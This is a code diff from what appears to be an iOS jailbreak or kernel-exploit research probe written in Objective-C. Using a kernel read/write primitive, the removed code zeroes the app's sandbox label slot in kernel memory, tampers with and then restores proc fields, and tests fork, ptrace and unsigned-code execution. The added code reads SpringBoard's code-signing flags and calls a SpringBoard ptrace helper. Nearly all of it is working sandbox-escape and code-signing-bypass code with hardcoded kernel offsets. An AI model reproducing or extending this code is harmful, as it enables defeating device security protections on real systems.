@@ -530,14 +530,7 @@ static void P1rPostExecAll(uint64_t mapAddr) {
 }
 
 
-#import <dirent.h>
-static void P1z7LogState(const char* tag, uint64_t txmAS, uint64_t procRO, uint64_t selfProc) {
-    uint8_t ab = 0xee; TXMP1Read(txmAS + 0x30, &ab, 1);
-    uint32_t csf = 0; TXMP1Read(procRO + 0x24, &csf, 4);
-    uint32_t lflag = 0; TXMP1Read(selfProc + 0x448, &lflag, 4);
-    uint32_t csop = 0; csops(getpid(), 0, &csop, 4);
-    TXMP1_LOG(@"P1Z7 STATE [%s] allowByte=%u csflags=%#x csops=%#x p_lflag=%#x", tag, ab, csf, csop, lflag);
-}
+extern BOOL krw_duo_springboard_ptrace_helper(int targetPid, const char* exePath, const char* outPath, krw_log_block_t logger, NSError** error);
 
 void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
     void (^finish)(BOOL) = [completion copy];
@@ -545,10 +538,9 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       signal(SIGPIPE, SIG_IGN);
       P1rInstallTrap();
       NSString* docsDir = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z7b.log"];
+      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z8.log"];
       gTraceFd = open([tracePath UTF8String], O_WRONLY | O_CREAT | O_TRUNC, 0644);
-      TXMP1_LOG(@"TXMP1 PROBE START v1z7b (KRW clear self Sandbox label slot -> PT_TRACE_ME -> cs_allow_invalid -> RWX tests)");
-
+      TXMP1_LOG(@"TXMP1 PROBE START v1z8 (SpringBoard debugserver access + harmless --help posix_spawn; zero KRW writes)");
       int st = -1;
       for (int attempt = 0; attempt < 6; attempt++) {
           st = krw_init(^(NSString* line) { TXMP1_LOG(@"krw: %@", line); });
@@ -576,125 +568,32 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
           finish(NO);
           return;
       }
-      uint64_t selfProc = 0, selfTask = 0, firstThread = 0, firstTro = 0; uint32_t firstCtid = 0;
-      RCDemoResolveProcByPID(getpid(), &selfProc);
-      RCDemoResolveTaskForProc(selfProc, &selfTask, &firstThread, &firstTro, &firstCtid);
-      uint64_t map = RCDemoPointerForAccess(TXMP1Read64(selfTask + 0x28));
-      uint64_t pmap = RCDemoPointerForAccess(TXMP1Read64(map + 0x58));
-      uint64_t txmAS = RCDemoPointerForAccess(TXMP1Read64(pmap + 0x88));
-      uint64_t procRO = RCDemoPointerForAccess(TXMP1Read64(selfProc + 0x18));
-      P1z7LogState("baseline", txmAS, procRO, selfProc);
-
-      // Resolve our ucred -> cr_label and Sandbox slot (label+0x10 on 24B156 verified by krw_duo_patch_sbx_krw)
-      uint64_t ucred = RCDemoPointerForAccess(TXMP1Read64(procRO + 0x30));
-      uint64_t crLabel = RCDemoPointerForAccess(TXMP1Read64(ucred + 0x78));
-      uint64_t slotOff = 0x10;
-      uint64_t slotAddr = crLabel + slotOff;
-      uint32_t sbxSlotGlobal = 0;
-      TXMP1Read(0xfffffff0080bfd44ULL + info.kernelSlide, &sbxSlotGlobal, 4);
-      uint64_t origSlotVal = TXMP1Read64(slotAddr);
-      TXMP1_LOG(@"P1Z7 LABEL ucred=%#llx crLabel=%#llx sbxSlotGlobal=%u slotAddr=%#llx origSlotVal=%#llx",
-                (unsigned long long)ucred, (unsigned long long)crLabel, sbxSlotGlobal,
-                (unsigned long long)slotAddr, (unsigned long long)origSlotVal);
-
-      // Check whether SpringBoard shares our cr_label (if shared, abort write to protect SpringBoard)
-      uint64_t sbProc = 0, sbUcred = 0, sbCrLabel = 0;
-      RCDemoResolveProcByPID(37, &sbProc);
-      if (sbProc) {
+      uint64_t sbProc = 0;
+      if (RCDemoResolveProcByPID(37, &sbProc) && sbProc) {
           uint64_t sbProcRO = RCDemoPointerForAccess(TXMP1Read64(sbProc + 0x18));
-          sbUcred = RCDemoPointerForAccess(TXMP1Read64(sbProcRO + 0x30));
-          sbCrLabel = RCDemoPointerForAccess(TXMP1Read64(sbUcred + 0x78));
+          uint32_t sbCsf = 0; TXMP1Read(sbProcRO + 0x24, &sbCsf, 4);
+          TXMP1_LOG(@"P1Z8 SpringBoard csflags=%#x (proc=%#llx)", sbCsf, (unsigned long long)sbProc);
       }
-      TXMP1_LOG(@"P1Z7 SHARE CHECK sbUcred=%#llx sbCrLabel=%#llx sameLabel=%d",
-                (unsigned long long)sbUcred, (unsigned long long)sbCrLabel, sbCrLabel == crLabel);
+      uint64_t selfProc = 0;
+      RCDemoResolveProcByPID(getpid(), &selfProc);
+      uint64_t selfProcRO = RCDemoPointerForAccess(TXMP1Read64(selfProc + 0x18));
+      uint32_t csf0 = 0; TXMP1Read(selfProcRO + 0x24, &csf0, 4);
+      TXMP1_LOG(@"P1Z8 Terminus csflags before=%#x", csf0);
 
-      typedef int (*SBCheckFn)(pid_t, const char*, int, ...);
-      SBCheckFn sbCheck = (SBCheckFn)dlsym(RTLD_DEFAULT, "sandbox_check");
-      int sbFile0 = sbCheck ? sbCheck(getpid(), "file-read-data", 1, "/private/var") : -999;
-      int sbFork0 = sbCheck ? sbCheck(getpid(), "process-fork", 0) : -999;
-      DIR* d0 = opendir("/private/var");
-      int op0 = d0 ? 1 : 0; if (d0) closedir(d0);
-      errno = 0;
-      int pt0 = ptrace(0 /*PT_TRACE_ME*/, getpid(), NULL, 0); int pte0 = errno;
-      TXMP1_LOG(@"P1Z7 BASELINE sbFile=%d sbFork=%d opendirVar=%d ptraceTraceMe=%d errno=%d", sbFile0, sbFork0, op0, pt0, pte0);
+      NSString* exePath = NSBundle.mainBundle.executablePath;
+      NSError* rcErr = nil;
+      BOOL rcOk = krw_duo_springboard_ptrace_helper(getpid(), [exePath UTF8String], [docsDir UTF8String], ^(NSString* line) { TXMP1_LOG(@"RC: %@", line); }, &rcErr);
+      TXMP1_LOG(@"P1Z8 RC returned ok=%d err=%@ quarantined=%d", rcOk, rcErr.localizedDescription, krw_duo_worker_io_quarantined());
 
-      uint64_t origLflagQ = TXMP1Read64(selfProc + 0x448);
-      uint64_t origDf0Q = TXMP1Read64(selfProc + 0xdf0);
-      uint64_t origPpidQ = TXMP1Read64(selfProc + 0x460);
-      BOOL safeToWrite = (crLabel >= gKmapMin && origSlotVal != 0 && sbCrLabel != crLabel);
-      TXMP1_LOG(@"P1Z7 safeToWrite=%d", safeToWrite);
+      uint32_t csf1 = 0; TXMP1Read(selfProcRO + 0x24, &csf1, 4);
+      TXMP1_LOG(@"P1Z8 Terminus csflags after=%#x", csf1);
 
-      if (safeToWrite) {
-          struct sigaction sa; memset(&sa, 0, sizeof(sa)); sa.sa_handler = P1rSigHandler;
-          sigaction(SIGSEGV, &sa, NULL); sigaction(SIGBUS, &sa, NULL); sigaction(SIGILL, &sa, NULL);
-
-          volatile BOOL needRestore = NO;
-          int j1 = sigsetjmp(gP1rJmp, 1);
-          if (j1 == 0) {
-              int wr = krw_ane_write64(slotAddr, 0);
-              uint64_t rb = TXMP1Read64(slotAddr);
-              if (rb == 0) needRestore = YES;
-              TXMP1_LOG(@"P1Z7 CLEAR krw_kwrite64 ret=%d readback=%#llx", wr, (unsigned long long)rb);
-              if (rb == 0) {
-                  int sbFile1 = sbCheck ? sbCheck(getpid(), "file-read-data", 1, "/private/var") : -999;
-                  int sbFork1 = sbCheck ? sbCheck(getpid(), "process-fork", 0) : -999;
-                  DIR* d1 = opendir("/private/var");
-                  int op1 = d1 ? 1 : 0; if (d1) closedir(d1);
-                  TXMP1_LOG(@"P1Z7 AFTER-CLEAR sbFile=%d sbFork=%d opendirVar=%d", sbFile1, sbFork1, op1);
-
-                  // Quick harmless fork test (child exits immediately with status 7)
-                  errno = 0;
-                  pid_t fp = fork();
-                  if (fp == 0) { _exit(7); }
-                  int fe = errno;
-                  TXMP1_LOG(@"P1Z7 FORK ret=%d errno=%d", (int)fp, fe);
-                  if (fp > 0) {
-                      int stc = 0; pid_t wp = waitpid(fp, &stc, 0);
-                      TXMP1_LOG(@"P1Z7 FORK child reaped wp=%d status=%#x", (int)wp, stc);
-                  }
-
-                  errno = 0;
-                  int pt1 = ptrace(0 /*PT_TRACE_ME*/, getpid(), NULL, 0); int pte1 = errno;
-                  TXMP1_LOG(@"P1Z7 AFTER-CLEAR ptrace(PT_TRACE_ME) ret=%d errno=%d", pt1, pte1);
-                  P1z7LogState("after-pt-while-cleared", txmAS, procRO, selfProc);
-              }
-          } else {
-              TXMP1_LOG(@"P1Z7 CAUGHT signal=%d during clear/test block", j1);
-          }
-
-          int j2 = sigsetjmp(gP1rJmp, 1);
-          if (j2 == 0) {
-              if (needRestore || TXMP1Read64(slotAddr) == 0) {
-                  int rw = krw_ane_write64(slotAddr, origSlotVal);
-                  uint64_t rb2 = TXMP1Read64(slotAddr);
-                  TXMP1_LOG(@"P1Z7 RESTORE slot krw_kwrite64 ret=%d readback=%#llx match=%d", rw, (unsigned long long)rb2, rb2 == origSlotVal);
-              }
-              uint64_t curLQ = TXMP1Read64(selfProc + 0x448);
-              if (curLQ != origLflagQ) krw_ane_write64(selfProc + 0x448, origLflagQ);
-              uint64_t curD = TXMP1Read64(selfProc + 0xdf0);
-              if (curD != origDf0Q) krw_ane_write64(selfProc + 0xdf0, origDf0Q);
-              uint64_t curP = TXMP1Read64(selfProc + 0x460);
-              if (curP != origPpidQ) krw_ane_write64(selfProc + 0x460, origPpidQ);
-              TXMP1_LOG(@"P1Z7 RESTORE flags 448=%#llx->%#llx df0=%#llx->%#llx 460=%#llx->%#llx",
-                        (unsigned long long)curLQ, (unsigned long long)TXMP1Read64(selfProc + 0x448),
-                        (unsigned long long)curD, (unsigned long long)TXMP1Read64(selfProc + 0xdf0),
-                        (unsigned long long)curP, (unsigned long long)TXMP1Read64(selfProc + 0x460));
-          } else {
-              TXMP1_LOG(@"P1Z7 CAUGHT signal=%d during restore", j2);
-          }
-
-          P1z7LogState("post-restore", txmAS, procRO, selfProc);
-          uint8_t abFinal = 0; TXMP1Read(txmAS + 0x30, &abFinal, 1);
-          if (abFinal == 1) {
-              TXMP1_LOG(@"P1Z7 allowByte==1! Running POSTEXEC unsigned code tests...");
-              P1rPostExecAll(map);
-          } else {
-              TXMP1_LOG(@"P1Z7 allowByte still %u after PT_TRACE_ME", abFinal);
-          }
+      if (krw_duo_worker_io_quarantined()) {
+          TXMP1_LOG(@"RemoteCall quarantined; parking forever without deinit/exit");
+          for (;;) sleep(3600);
       }
-
       int ds = krw_deinit();
-      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d v1z7b finished", ds);
+      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d v1z8 PASS", ds);
       finish(ds == KRWStatusOK);
     });
 }
